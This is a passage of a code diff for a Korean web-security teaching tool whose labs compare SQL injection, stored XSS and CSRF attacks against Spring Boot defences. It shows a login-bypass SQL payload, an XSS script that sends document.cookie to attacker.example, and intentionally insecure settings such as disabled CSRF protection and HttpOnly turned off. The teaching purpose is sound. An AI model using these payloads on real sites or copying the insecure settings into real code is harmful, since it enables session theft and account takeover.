CORS, 악성 페이지의 스크립트가 로그인해 둔 웹메일의 내용을 읽어 가지 못하게 하려는 목적), MDN의 Using the Fetch API(다른 출처 서버가 허락 헤더를 보내지 않으면 브라우저가 응답을 호출한 쪽에 공유하지 않음)입니다. 브라우저가 서버의 응답을 받은 뒤에 허락 표시를 확인한다는 순서와 "로그인해 둔 다른 사이트의 내용을 지킨다"는 목적은 문서의 설명을 따른 것이고, 쿠키가 실제로 함께 가는지는 실행하지 않았습니다. 화면에서 줄인 것은 페이지를 받는 과정, 요청과 응답의 헤더, 응답의 본문 해석입니다. 요청은 특별한 헤더가 없는 평범한 GET 하나만 다뤘습니다. 요청을 보내기 전에 서버에 먼저 묻는 경우(사전 요청), 쿠키를 함께 보내는 요청, 서버가 읽기를 허락하는 방법(CORS)은 "세부 동작 실습: CORS"에서, 출처를 노린 공격은 "세부 동작 실습: 웹 공격 세 가지"에서, 다른 사이트의 페이지를 프레임에 끼워 넣는 일은 "세부 동작 실습: 클릭재킹과 오픈 리다이렉트"에서 다룹니다. 이미지나 스크립트 파일을 다른 출처에서 불러 오는 것(임베딩)은 보통 허용된다는 것과 나머지 출처 규칙(쿠키, 저장소 등)도 이 실습에서 다루지 않았습니다.',
 });
 
 Lab.register({
@@ -25577,7 +25586,7 @@ Lab.register({
   controls: [
     { id: 'atk', label: '공격 종류', type: 'select', value: 'sqli', options: [['sqli', 'SQL Injection'], ['xss', 'XSS (저장형)'], ['csrf', 'CSRF']] },
     { id: 'd1', label: '방어', type: 'select', value: 'none', options: [['none', '없음 (문자열을 이어 붙여 SQL 생성)'], ['bind', '파라미터 바인딩 (PreparedStatement)']], show: function (c) { return c.atk === 'sqli'; } },
-    { id: 'd2', label: '방어', type: 'select', value: 'none', options: [['none', '없음 (입력을 그대로 화면에 출력)'], ['escape', '출력할 때 이스케이프'], ['httponly', '세션 쿠키에 HttpOnly만 설정']], show: function (c) { return c.atk === 'xss'; } },
+    { id: 'd2', label: '방어', type: 'select', value: 'none', options: [['none', '없음 (입력을 그대로 화면에 출력, 세션 쿠키의 HttpOnly도 끔)'], ['escape', '출력할 때 이스케이프'], ['httponly', '세션 쿠키에 HttpOnly만 (스프링 부트 기본)']], show: function (c) { return c.atk === 'xss'; } },
     { id: 'd3', label: '방어', type: 'select', value: 'none', options: [['none', '없음 (CSRF 보호를 끄고, 세션 쿠키가 SameSite=None)'], ['token', 'CSRF 토큰 검증 (스프링 시큐리티 기본)'], ['samesite', '세션 쿠키에 SameSite=Lax만 (CSRF 보호는 끔)']], show: function (c) { return c.atk === 'csrf'; } },
   ],
   presets: [
@@ -25592,8 +25601,8 @@ Lab.register({
   ],
   code: function (c) {
     if (c.atk === 'sqli') return c.d1 === 'none' ? '// 입력을 문자열로 이어 붙인다 (메서드 안의 줄만 보임. 클래스·메서드 선언, import, email·password·statement의 선언은 생략)\nString sql = "SELECT * FROM member WHERE email = \'" + email\n           + "\' AND password = \'" + password + "\'";\nResultSet rs = statement.executeQuery(sql);' : '// 자리 표시자(?)를 쓰고 값은 따로 넘긴다 (메서드 안의 줄만 보임. 클래스·메서드 선언, import, email·password·connection의 선언은 생략)\nString sql = "SELECT * FROM member WHERE email = ? AND password = ?";\nPreparedStatement ps = connection.prepareStatement(sql);\nps.setString(1, email);\nps.setString(2, password);\nResultSet rs = ps.executeQuery();\n\n// JPA의 파라미터 바인딩, MyBatis의 #{}도 내부적으로 이 방식이다';
-    if (c.atk === 'xss') return c.d2 === 'escape' ? '\x3c!-- Thymeleaf: th:text는 자동으로 이스케이프한다 -->\n<p th:text="${comment.content}"></p>\n\n\x3c!-- < 는 &lt; 로, > 는 &gt; 로 바뀌어 출력된다 -->' : '\x3c!-- 입력을 HTML로 그대로 출력한다 -->\n<p th:utext="${comment.content}"></p>' + (c.d2 === 'httponly' ? '\n\n# 세션 쿠키 설정\nserver.servlet.session.cookie.http-only=true' : '');
-    return c.d3 === 'token' ? '// 보안 설정 클래스의 본문만 보임 (클래스 선언과 import는 생략)\n@Bean\nSecurityFilterChain filterChain(HttpSecurity http) throws Exception {\n    http.authorizeHttpRequests(auth -> auth.anyRequest().authenticated())\n        .formLogin(Customizer.withDefaults());\n    // csrf(...)를 따로 적지 않으면 CSRF 보호가 켜진 채다(스프링 시큐리티 기본).\n    // POST 같은 요청에 _csrf 값이 없거나 틀리면 CsrfFilter가 403으로 거절한다.\n    return http.build();\n}\n\n\x3c!-- 이체 화면 (Thymeleaf). th:action을 쓴 POST 폼에는 숨은 입력 _csrf가 자동으로 들어간다 -->\n<form method="post" th:action="@{/transfer}">\n    \x3c!-- 보내지는 HTML: <input type="hidden" name="_csrf" value="(세션마다 다른 값)"> -->\n</form>' : '// 컨트롤러 클래스의 본문만 보임 (클래스 선언과 import는 생략)\n@PostMapping("/transfer")\nvoid transfer(@RequestParam String to, @RequestParam long amount) {\n    // 세션 쿠키로 로그인 사용자를 확인하고 이체한다\n}' + (c.d3 === 'samesite' ? '\n\n// CSRF 보호를 끈 상태: http.csrf(csrf -> csrf.disable())\n\n# 세션 쿠키 설정 (브라우저가 다른 사이트에서 시작된 POST에 이 쿠키를 붙이지 않게 한다)\nserver.servlet.session.cookie.same-site=lax' : '\n\n// CSRF 검증 없음: http.csrf(csrf -> csrf.disable())\n\n# 세션 쿠키 설정\n# SameSite=None은 Secure와 함께 써야 한다\nserver.servlet.session.cookie.same-site=none\nserver.servlet.session.cookie.secure=true');
+    if (c.atk === 'xss') return (c.d2 === 'escape' ? '\x3c!-- Thymeleaf: th:text는 자동으로 이스케이프한다 -->\n<p th:text="${comment.content}"></p>\n\n\x3c!-- < 는 &lt; 로, > 는 &gt; 로 바뀌어 출력된다 -->' : '\x3c!-- 입력을 HTML로 그대로 출력한다 -->\n<p th:utext="${comment.content}"></p>') + (c.d2 === 'httponly' ? '\n\n# 세션 쿠키 설정 (스프링 부트의 기본값)\nserver.servlet.session.cookie.http-only=true' : c.d2 === 'escape' ? '\n\n# 세션 쿠키 설정 (이스케이프만 비교하려고 HttpOnly를 끔)\nserver.servlet.session.cookie.http-only=false' : '\n\n# 세션 쿠키 설정 (스프링 부트는 기본으로 HttpOnly를 붙인다)\nserver.servlet.session.cookie.http-only=false');
+    return c.d3 === 'token' ? '// 보안 설정 클래스의 본문만 보임 (클래스 선언과 import는 생략)\n@Bean\nSecurityFilterChain filterChain(HttpSecurity http) throws Exception {\n    http.authorizeHttpRequests(auth -> auth.anyRequest().authenticated())\n        .formLogin(Customizer.withDefaults());\n    // csrf(...)를 따로 적지 않으면 CSRF 보호가 켜진 채다(스프링 시큐리티 기본).\n    // POST 같은 요청에 _csrf 값이 없거나 틀리면 CsrfFilter가 403으로 거절한다.\n    return http.build();\n}\n\n\x3c!-- 이체 화면 (Thymeleaf). th:action을 쓴 POST 폼에는 숨은 입력 _csrf가 자동으로 들어간다 -->\n<form method="post" th:action="@{/transfer}">\n    \x3c!-- 보내지는 HTML: <input type="hidden" name="_csrf" value="(세션마다 다른 값)"> -->\n</form>\n\n# 세션 쿠키 설정 (방어 없음과 같게 두어, 쿠키가 붙어 와도 막히는지 본다)\nserver.servlet.session.cookie.same-site=none\nserver.servlet.session.cookie.secure=true' : '// 컨트롤러 클래스의 본문만 보임 (클래스 선언과 import는 생략)\n@PostMapping("/transfer")\nvoid transfer(@RequestParam String to, @RequestParam long amount) {\n    // 세션 쿠키로 로그인 사용자를 확인하고 이체한다\n}' + (c.d3 === 'samesite' ? '\n\n// CSRF 보호를 끈 상태: http.csrf(csrf -> csrf.disable())\n\n# 세션 쿠키 설정 (브라우저가 다른 사이트에서 시작된 POST에 이 쿠키를 붙이지 않게 한다)\nserver.servlet.session.cookie.same-site=lax' : '\n\n// CSRF 검증 없음: http.csrf(csrf -> csrf.disable())\n\n# 세션 쿠키 설정\n# SameSite=None은 Secure와 함께 써야 한다\nserver.servlet.session.cookie.same-site=none\nserver.servlet.session.cookie.secure=true');
   },
   label: function (c) { return { sqli: 'SQL Injection · ' + (c.d1 === 'none' ? '방어 없음' : '바인딩'), xss: 'XSS · ' + { none: '방어 없음', escape: '이스케이프', httponly: 'HttpOnly만' }[c.d2], csrf: 'CSRF · ' + { none: '방어 없음', samesite: 'SameSite=Lax만', token: 'CSRF 토큰' }[c.d3] }[c.atk]; },
   columns: ['공격 결과', '피해', '막은 지점'],
@@ -25606,13 +25615,13 @@ Lab.register({
       if (c.d1 === 'none') {
         box.push(['서버가 만든 SQL', "SELECT * FROM member\n WHERE email = 'admin@shop.example'\n   AND password = '' OR '1'='1'"]);
         push("서버가 입력을 SQL 문자열에 그대로 이어 붙였습니다. 입력의 작은따옴표가 SQL의 문자열을 닫아 버리고, 뒤의 OR '1'='1' 이 SQL 문법의 일부가 됐습니다.", 'bad');
-        box.push(['DB의 실행 결과', "조건이 항상 참 → 회원 행이 반환됨\n→ 비밀번호를 몰라도 로그인 성공"]);
-        push("'1'='1'은 언제나 참이므로 WHERE 조건 전체가 참이 됩니다. 회원 행이 조회되어 서버는 로그인에 성공했다고 판단합니다.", 'bad');
+        box.push(['DB의 실행 결과', "조건이 항상 참 → 회원 행이 모두 반환됨\n→ 비밀번호를 몰라도 로그인 성공"]);
+        push("AND가 OR보다 먼저 묶이므로 조건은 (email = ... AND password = '') OR '1'='1' 이 됩니다. '1'='1'은 언제나 참이라 WHERE 조건 전체가 참이 되고, 회원 행이 모두 조회됩니다. 서버는 행이 있으므로 로그인에 성공했다고 판단합니다.", 'bad');
         res = '성공'; harm = '비밀번호 없이 로그인 (다른 데이터 조회도 가능)';
         sum.push('입력값이 "값"이 아니라 "SQL 문법"으로 해석된 것이 원인입니다. 같은 방법으로 UNION을 덧붙여 다른 테이블의 데이터까지 조회하게 만들 수도 있습니다. 세미콜론 뒤에 DELETE 같은 문장을 하나 더 붙이는 공격이 통하는지는 드라이버와 DB에 따라 다릅니다. 예를 들어 MySQL Connector/J는 기본 설정(allowMultiQueries=false)에서 여러 문장을 한 번에 실행하지 않아 막히지만, 여러 문장을 한 번에 실행하는 드라이버나 설정에서는 통할 수 있습니다.');
       } else {
-        box.push(['서버가 DB에 보낸 것', "SQL 틀: SELECT * FROM member WHERE email = ? AND password = ?\n값 1: admin@shop.example\n값 2: ' OR '1'='1"]);
-        push('서버는 SQL의 틀과 값을 따로 보냅니다. DB는 틀을 먼저 해석해 구조를 확정한 뒤, 값을 자리 표시자에 넣습니다. 값 안에 무엇이 들어 있든 SQL 문법으로 해석되지 않습니다.', 'good');
+        box.push(['DB가 받은 SQL (MySQL Connector/J 기본 설정)', "SELECT * FROM member\n WHERE email = 'admin@shop.example'\n   AND password = ''' OR ''1''=''1'"]);
+        push("PreparedStatement에 넘긴 값은 SQL 문법이 아니라 값으로만 들어갑니다. 이 실습의 드라이버(MySQL Connector/J)는 기본 설정에서 값을 작은따옴표로 감싼 문자열 하나로 만들어 SQL에 넣고, 값 안의 작은따옴표는 두 번 겹쳐 적어('') 글자로 남깁니다. 그래서 입력의 작은따옴표가 SQL의 문자열을 닫지 못합니다. 접속 설정에 useServerPrepStmts=true를 주면 드라이버가 SQL 틀과 값을 따로 보내고, DB가 틀을 먼저 해석한 뒤 값을 넣습니다. 어느 쪽이든 값 안의 글자는 SQL 문법으로 해석되지 않습니다.", 'good');
         box.push(['DB의 실행 결과', "password 컬럼이 문자열 ' OR '1'='1 과 같은 행을 찾음\n→ 0건 → 로그인 실패"]);
         push("DB는 비밀번호가 글자 그대로 ' OR '1'='1 인 회원을 찾습니다. 그런 회원은 없으므로 로그인에 실패합니다.", 'good');
         res = '실패'; harm = '없음'; where = '파라미터 바인딩';
@@ -25631,8 +25640,8 @@ Lab.register({
       } else {
         box.push(['피해자 브라우저가 받은 HTML', "<p>\x3cscript> fetch('https://attacker.example/c?v=' + document.cookie) \x3c/script></p>"]);
         push('다른 사용자가 그 게시글을 엽니다. 서버가 댓글을 HTML에 그대로 넣어 보냈습니다. 브라우저는 이것이 댓글인지 사이트가 넣은 스크립트인지 구별하지 못하고 실행합니다.', 'bad');
-        if (c.d2 === 'none') { box.push(['피해자 브라우저에서 일어난 일', '스크립트 실행 → document.cookie의 세션 ID가 공격자 서버로 전송됨']); push('스크립트가 피해자의 세션 쿠키를 읽어 공격자 서버로 보냅니다. 공격자는 그 세션 ID로 피해자인 척 로그인된 상태가 됩니다.', 'bad'); res = '성공'; harm = '세션 탈취 (계정 도용)'; sum.push('XSS는 공격자의 스크립트가 피해자의 브라우저에서, 그 사이트의 권한으로 실행되는 공격입니다.'); }
-        else { box.push(['피해자 브라우저에서 일어난 일', '스크립트 실행 → document.cookie에 세션 쿠키가 보이지 않음 (HttpOnly)\n하지만 스크립트는 이 페이지에서 무엇이든 할 수 있음']); push('HttpOnly 쿠키는 스크립트에서 읽을 수 없어서 세션 ID는 빠져나가지 않습니다. 그러나 스크립트 자체는 실행됐으므로, 피해자의 이름으로 글을 쓰거나 화면을 바꾸는 요청을 그 자리에서 보낼 수 있습니다.', 'bad'); res = '일부 성공'; harm = '쿠키는 지켰지만 피해자 권한으로 요청 가능'; where = 'HttpOnly (쿠키 읽기만 막음)'; sum.push('HttpOnly는 피해를 줄이는 보조 수단일 뿐 XSS 자체를 막지 못합니다. 출력 이스케이프와 함께 써야 합니다.'); }
+        if (c.d2 === 'none') { box.push(['피해자 브라우저에서 일어난 일', '스크립트 실행 → document.cookie의 세션 ID가 공격자 서버로 전송됨']); push('스크립트가 피해자의 세션 쿠키를 읽어 공격자 서버로 보냅니다. 공격자는 그 세션 ID로 피해자인 척 로그인된 상태가 됩니다.', 'bad'); res = '성공'; harm = '세션 탈취 (계정 도용)'; sum.push('XSS는 공격자의 스크립트가 피해자의 브라우저에서, 그 사이트의 권한으로 실행되는 공격입니다.'); sum.push('스프링 부트는 세션 쿠키(JSESSIONID)에 HttpOnly를 기본으로 붙이므로, 기본 설정이라면 스크립트가 세션 ID를 읽지 못합니다. 이 "방어 없음"은 그것을 끈(http-only=false) 상태입니다.'); }
+        else { box.push(['피해자 브라우저에서 일어난 일', '스크립트 실행 → document.cookie에 세션 쿠키가 보이지 않음 (HttpOnly)\n하지만 스크립트는 이 페이지에서 무엇이든 할 수 있음']); push('HttpOnly 쿠키는 스크립트에서 읽을 수 없어서 세션 ID는 빠져나가지 않습니다. 그러나 스크립트 자체는 실행됐으므로, 피해자의 이름으로 글을 쓰거나 화면을 바꾸는 요청을 그 자리에서 보낼 수 있습니다.', 'bad'); res = '일부 성공'; harm = '쿠키는 지켰지만 피해자 권한으로 요청 가능'; where = 'HttpOnly (쿠키 읽기만 막음)'; sum.push('HttpOnly는 피해를 줄이는 보조 수단일 뿐 XSS 자체를 막지 못합니다. 출력 이스케이프와 함께 써야 합니다. 스프링 부트는 세션 쿠키에 HttpOnly를 기본으로 붙입니다.'); }
       }
     }
     if (c.atk === 'csrf') {
@@ -25664,7 +25673,7 @@ Lab.register({
     P.box('res', 16, 352, 648, 36, { cls: n < 3 ? 'ghost' : k === 'bad' ? 'bad' : 'good', title: '공격 결과', right: n < 3 ? '진행 중' : k === 'bad' ? '공격 성공' : '막음' });
     P.note('위에서 아래로 진행합니다. 공격자가 넣은 값이 가운데에서 어떻게 다뤄지느냐에 따라 맨 아래 결과가 갈립니다. 줄이 길면 잘려 보이므로 전체 내용은 오른쪽 화면에서 확인하세요.');
   },
-  assume: '세 공격 모두 원리를 보이기 위한 교과서적인 예이며, OWASP의 설명과 스프링 시큐리티 문서의 방어 방식을 따랐습니다. 비밀번호를 SQL에서 직접 비교하는 로그인 코드는 SQL Injection을 설명하기 위한 것으로, 실제로는 비밀번호를 해시로 저장하고 애플리케이션에서 검증합니다. 방어는 한 가지만 켠 상태를 비교했지만 실무에서는 여러 방어를 겹쳐 씁니다. 세 공격 모두 일부를 실제로 실행해 확인했습니다. SQL Injection은 실제 SQL 엔진(SQLite)에서 문자열 연결은 1행이 조회되고 바인딩은 0행이었습니다. XSS는 실제 브라우저(크로미움 기반)에서 그대로 출력한 댓글의 스크립트가 실행되어 쿠키를 읽었고, 이스케이프하면 실행되지 않았으며, HttpOnly 쿠키는 스크립트가 실행돼도 보이지 않았습니다. CSRF는 다른 사이트에서 자동 제출한 POST에 SameSite=None 쿠키는 붙었고 SameSite=Lax 쿠키는 붙지 않았습니다. SameSite를 지정하지 않은 쿠키는 발급 직후에는 붙었지만 2분쯤 지난 뒤에는 붙지 않았습니다. CSRF의 서버 쪽은 스프링 부트 4.1.1·스프링 시큐리티 7.1.1 서버를 띄워 확인했습니다. CSRF 보호를 끄지 않은 서버는 세션 쿠키가 붙었지만 _csrf 값이 없거나 틀린 POST를 403으로 거절해 이체 메서드가 실행되지 않았고, 화면이 받은 _csrf 값을 함께 보낸 POST는 200으로 처리했습니다. csrf.disable()로 끈 서버는 세션 쿠키만 붙은 POST를 그대로 이체했고, same-site=lax 설정은 Set-Cookie에 SameSite=Lax를 붙일 뿐 서버의 처리는 같았습니다. 쿠키가 붙지 않은 POST는 로그인 화면으로 돌려보냈습니다(302). Thymeleaf가 th:action을 쓴 POST 폼에 _csrf 숨은 입력을 넣는 것은 스프링 시큐리티 문서를 따랐습니다(실행 환경에 Thymeleaf가 없음). CSRF 토큰을 기본 방어로, SameSite를 함께 쓰는 보조 방어로 둔 것은 OWASP CSRF Prevention Cheat Sheet와 스프링 시큐리티 문서(Cross Site Request Forgery)를 따랐습니다.',
+  assume: '세 공격 모두 원리를 보이기 위한 교과서적인 예이며, OWASP의 설명과 스프링 시큐리티 문서의 방어 방식을 따랐습니다. 비밀번호를 SQL에서 직접 비교하는 로그인 코드는 SQL Injection을 설명하기 위한 것으로, 실제로는 비밀번호를 해시로 저장하고 애플리케이션에서 검증합니다. 방어는 한 가지만 켠 상태를 비교했지만 실무에서는 여러 방어를 겹쳐 씁니다. 여덟 가지 조합 모두 실제 프로그램으로 실행해 대조했습니다. 서버는 스프링 부트 4.1.1, 스프링 시큐리티 7.1.1, Thymeleaf 3.1.5로 띄웠고, 코드 칸의 코드(SQL을 만드는 줄, 템플릿의 th:utext와 th:text 줄, filterChain, 이체 메서드, 세션 쿠키 설정)를 실습 파일에서 그대로 뽑아 넣었습니다. DB는 MySQL 8.4와 MySQL Connector/J 9.7.0, 브라우저는 이 컴퓨터의 Chrome 158(창 없이 실행)이고, 화면의 이름(shop.example, bank.example, attacker.example)은 Chrome이 이 컴퓨터에 띄운 시험 서버로 연결하게 했습니다(https, 자체 서명 인증서). 공격은 이 실습을 위해 띄운 시험 서버에만 보냈습니다. SQL Injection은 화면의 값을 로그인 폼의 POST로 보냈습니다. 문자열을 이어 붙인 코드는 회원 2명이 모두 조회되어 로그인에 성공했고, MySQL이 받은 SQL은 단계의 상자와 같았습니다. PreparedStatement는 0행이었고, MySQL이 받은 SQL에는 값의 작은따옴표가 두 번 겹쳐 적혀 있었습니다(Connector/J 기본 설정). useServerPrepStmts=true에서는 틀(?)을 먼저 준비하고 값을 따로 실행했습니다(MySQL의 performance_schema에서 확인). UNION을 덧붙인 값은 다른 테이블의 값을 로그인 결과로 꺼냈고, 세미콜론 뒤에 DELETE를 붙인 값은 기본 설정에서는 문법 오류로 실행되지 않았지만 allowMultiQueries=true에서는 회원 행을 모두 지웠습니다. XSS는 공격자 계정으로 화면의 댓글을 저장한 뒤 피해자 계정으로 게시글을 열었습니다. th:utext는 스크립트를 그대로 내보내 실행했고, 공격자 서버(attacker.example)가 받은 세션 ID로 게시판에 요청하면 피해자 계정으로 처리됐습니다. th:text는 <, >, 작은따옴표를 &lt;, &gt;, &#39;로 바꿔 내보내 스크립트가 실행되지 않았습니다. 스프링 부트는 세션 쿠키에 HttpOnly를 기본으로 붙이므로(쿠키 설정 없이 띄운 서버에서 확인), 방어 없음과 이스케이프만 켠 조합은 http-only=false로 띄웠습니다. HttpOnly가 있으면 스크립트는 실행됐지만 document.cookie가 비어 공격자 서버에 세션 ID가 가지 않았고, 같은 페이지의 _csrf 값을 읽어 피해자 이름으로 댓글을 쓰는 스크립트(화면에 없는 덧붙인 확인)는 성공했습니다. CSRF는 피해자로 bank.example에 로그인한 뒤 attacker.example의 페이지(단계 상자의 폼 그대로)를 열었습니다. SameSite=None 쿠키는 자동 제출된 POST에 붙었고, CSRF 보호를 끈 서버는 그대로 이체했습니다. CSRF 보호를 끄지 않은 서버는 쿠키가 붙었어도 _csrf 값이 없는 POST를 403으로 거절해 이체 메서드가 실행되지 않았고, th:action을 쓴 이체 화면의 폼에는 _csrf 숨은 입력이 들어가 그 폼의 POST는 이체됐습니다. SameSite=Lax 쿠키는 그 POST에 붙지 않았고 서버는 로그인 화면으로 돌려보냈습니다(302). 이때 서버가 쿠키 없이 온 요청에 새 세션 쿠키를 내려 주어 피해자의 브라우저는 로그아웃된 상태가 됐는데, 화면은 이를 다루지 않습니다. 요약에 적은 것도 실행했습니다. Lax 쿠키는 다른 사이트에서 링크로 넘어간 GET과, 같은 사이트의 다른 서브도메인(blog.bank.example)에서 자동 제출한 POST에는 붙었습니다. SameSite를 지정하지 않은 쿠키는 로그인 직후에는 붙고 2분이 지난 뒤(130초가 지난 뒤)에는 붙지 않았습니다. SameSite=None인데 Secure가 없는 쿠키는 Chrome이 받지 않아 로그인이 유지되지 않았습니다(이 확인만 http로 띄운 서버. https 요청의 세션 쿠키에는 Tomcat이 Secure를 스스로 붙였습니다). 브라우저 쪽 동작은 Chrome 158에서만 확인했고 다른 브라우저는 실행하지 않았습니다. 화면에 없는 시험용 부분은 이렇습니다. SQL Injection 서버는 스프링 시큐리티의 로그인을 쓰지 않고 폼의 POST를 그대로 받았고, 게시판 서버는 로그인을 요구하고 스프링 시큐리티의 기본 CSRF 보호를 켰으며, 이체 메서드에는 누가 얼마를 보냈는지 적는 줄 하나를 더했습니다. 화면의 attacker.example 주소는 시험 서버로 연결했을 뿐 그대로 썼습니다. CSRF 토큰을 기본 방어로, SameSite를 함께 쓰는 보조 방어로 둔 것은 OWASP CSRF Prevention Cheat Sheet와 스프링 시큐리티 문서(Cross Site Request Forgery)를 따랐습니다. JPA와 MyBatis의 바인딩, Authorization 헤더로 토큰을 보내는 API는 실행하지 않았습니다.',
 });
 
 Lab.register({
@@ -34915,7 +34924,7 @@ Lab.verify({
   httpver: ['part', 'nginx 1.27과 크로미움으로 연결 수·줄 서기·연결 수립 왕복을 실행해 대조, HTTP/3도 실제로 실행. 유실은 파일 6개에서만 확인, 시간은 가정한 값'],
   pwhash: ['run', 'JDK 21과 스프링 시큐리티 7.1.1에서 열두 가지 조합을 실행해 대조(시간은 실제로 잰 값)'],
   journey: ['run', 'nginx 1.27·스프링 부트 4.1.1·MySQL·dnsmasq와 curl로 열여섯 조합의 단계와 왕복 횟수를 실행해 대조(브라우저 역할은 curl, CDN은 nginx proxy_cache)'],
-  webattack: ['part', '세 공격의 일부를 SQLite, 브라우저, 스프링 시큐리티 서버로 확인'],
+  webattack: ['run', '여덟 가지 조합 모두 화면의 코드를 스프링 부트 4.1.1·스프링 시큐리티 7.1.1·Thymeleaf 3.1.5 서버와 MySQL 8.4(Connector/J 9.7.0)로 띄우고, 이 PC의 Chrome 158(창 없이 실행)로 공격해 대조함(SQL·HTML·쿠키·응답 상태·이체 실행 여부). 브라우저 동작은 Chrome에서만 확인함'],
   httpmsg: ['run', '화면의 코드를 가진 스프링 부트 4.1.1(톰캣 11, 스프링 시큐리티 7.1.1) 서버에 아홉 상황의 요청 글을 소켓으로 보내 응답 원문과 대조'],
   ctx: ['run', '리눅스에서 JDK 21로 54가지 조합을 실제로 잰 값'],
   cookie: ['run', 'Chrome 158(창 없이)과 시험 서버로 모든 조합을 실행해 대조. 브라우저를 끝냈다 같은 프로필로 다시 켜는 조합 포함(기본 시작 설정)'],
@@ -35164,7 +35173,7 @@ Lab.verify({ null_basic: ['run', 'JDK 21에서 여섯 가지 조합을 javax.too
 
 Lab.verify({ optional: ['run', 'JDK 21에서 스물네 가지 조합을 실행해 출력과 예외를 대조'] });
 
-Lab.verify({ origin_basic: ['part', '주소 다섯 가지의 출처 계산은 Node.js 24.18.0의 URL로, 응답을 읽는지와 요청이 서버에 도착했는지는 검증 환경의 Chrome(창 없이 실행)과 127.0.0.1 시험 서버로 포트·호스트·스킴 차이를 만들어 확인함. 화면의 shop.example 주소 자체와 브라우저의 모든 판단 규칙은 실행하지 않고 문서로 확인함'] });
+Lab.verify({ origin_basic: ['run', '화면의 주소 다섯 가지를 그대로 Chrome 158(창 없이 실행)에서 열어, 요청이 서버에 도착하는지와 스크립트가 응답을 읽는지를 127.0.0.1에 띄운 시험 서버(CORS 헤더 없음)로 대조함(화면의 이름과 포트는 --host-resolver-rules로 시험 서버에 연결). 출처 계산은 Node.js 24.18.0의 URL로도 대조함. Chrome에서만 확인함'] });
 
 Lab.verify({ ormwhy: ['run', 'JDBC 코드와 Hibernate 7.4.5를 H2에서 열두 가지 조합으로 실행해 대조'] });
 
@@ -35236,7 +35245,7 @@ Lab.verify({ subnet: ['part', '주소 계산과 같은 네트워크 판단 일�
 
 Lab.verify({ subquery: ['run', 'MySQL 8.4.11에서 서른여섯 가지 조합의 SQL을 그대로 실행해 오류 번호, 결과의 모든 행, EXPLAIN의 select_type, 상관 서브쿼리의 실행 횟수(EXPLAIN ANALYZE)를 대조'] });
 
-Lab.verify({ supplychain: ['part', '꾸민 라이브러리로 만든 개념 모형. 어떤 버전이 들어오는지는 열다섯 가지 조합을 Gradle 8.14.3으로 실제 해석해 대조했고, 취약·악성·가짜라는 판정은 꾸민 줄거리'] });
+Lab.verify({ supplychain: ['run', '꾸민 라이브러리(설명 파일과 해롭지 않은 jar)를 둔 로컬 저장소로 열다섯 가지 조합 모두 Gradle 8.14.3(JDK 21)에서 실제로 해석하고 내 프로젝트를 컴파일해 실행한 결과(들어온 버전, 잠금 파일, json-lite의 경로, 실제로 불린 클래스와 그 jar, 빌드 실패)와 대조함. 취약·악성·가짜라는 표시는 꾸민 줄거리이고, 판정은 실행으로 확인한 버전에 그 표시를 붙인 것'] });
 
 Lab.verify({ table_basic: ['run', 'H2 2.4.240에서 열여섯 가지 조합을 실행해 대조, 규칙은 MySQL 문서와 대조'] });
 
